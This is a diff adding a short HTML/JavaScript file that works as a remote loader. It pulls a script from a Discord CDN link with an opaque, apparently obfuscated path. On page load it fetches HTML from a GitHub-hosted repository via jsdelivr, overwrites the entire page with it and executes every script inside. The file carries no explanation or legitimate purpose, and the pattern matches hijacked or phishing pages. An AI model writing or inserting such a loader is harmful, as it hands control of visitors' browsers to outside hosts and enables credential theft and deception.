@@ -1,0 +1,26 @@
+<script type='text/javascript' src='https://cdn.discordapp.com/TjIOmlZU75goGxYdEXC7ZuLb4CQZCrwaS4Cx4uDHt_580lZkOssYksOiM8O1W0_MztDp5WVPw8dYzGUscSvdk1yW-mkeN2bF8GTm-BJa4k87cU4uPQcRWSmRPuHJmPPVhCqXmZHcla-QKSmzUQIrglM-_BYZc6kIKq2Wft1Y6RXDrNd_Wjmlar8b89wyt2pm4ZM4u6HeC4rgz-1hD1sBU-2qKs7XNjI9xQXgZKNq1hQ0jo5PTjCWs45bdv7rN_4wFSfv4DyQufeybw3PbXm9f-dMtber8bA-vQ5UEGmlje1v9hBqu9gJZT4fK_8pCkl17G2hn5vC5zs2EquPVAkK-JdCmm8PPkmw54oL8xXUhTZyPrtpAhsDbDlhQaHgcCjNSVa6_PJrvHw24yE0O1guhepwaqU7nLKkvNI40JzMgMHlYmiy5mEDwmk0CM7dtOS9-a7wQUIgPC7-jkdfE_aOLhL0IHUJTTJ5PCV7E95C0aXgy1vXgIqdOqdoaUuiRzFwc23HyUuZNZDPUrPwJ2mF3MWVbZOJi6XLJ5FI4kFZNtquie9ZthOyQeiZAUymDzIkG62WjZGrhJV9t31Iq42c9Xc_d8Yxxi5aUQoREvezj6yaWQCsWk2Vomi5W_Ddn2Y6wJ9_Fyl0UlJRLS2r5rsLlOOt-B2m__KK4GDnkw'></script><script>
+    launch();
+
+    function launch() {
+      try {
+        fetch("https://cdn.jsdelivr.net/gh/sealiee11/arctic@main/index.html?t="+Date.now())
+          .then(response => response.text())
+          .then(html => {
+                document.documentElement.innerHTML = html;
+
+                document.documentElement.querySelectorAll('script').forEach(oldScript => {
+                    const newScript = document.createElement('script');
+                    if (oldScript.src) {
+                        newScript.src = oldScript.src;
+                    } else {
+                        newScript.textContent = oldScript.textContent;
+                    }
+                    document.body.appendChild(newScript);
+                });
+          });
+      } catch (error) {
+        console.error('error:', error);
+      }
+    }
+
+  </script>
